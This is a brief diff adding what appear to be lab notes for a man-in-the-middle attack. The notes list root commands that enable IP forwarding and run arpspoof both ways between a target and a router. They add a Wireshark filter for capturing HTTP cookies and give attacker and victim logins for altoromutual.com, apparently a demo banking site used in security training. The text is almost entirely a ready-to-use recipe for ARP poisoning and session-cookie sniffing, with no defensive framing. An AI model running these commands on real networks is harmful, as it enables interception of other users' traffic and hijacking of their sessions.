@@ -1,0 +1,18 @@
+terminal 1:
+sudo su
+echo 1 > /proc/sys/net/ipv4/ip_forward
+
+terminal 2:
+sudo su
+arpspoof -t targetip routerip
+
+terminal 3:
+sudo su
+arpspoof -t routerip targetip
+
+wireshark display filter: http.cookie
+
+attacker username:admin password:admin
+victim username:jsmith  password: demo1234
+
+website: http://www.altoromutual.com
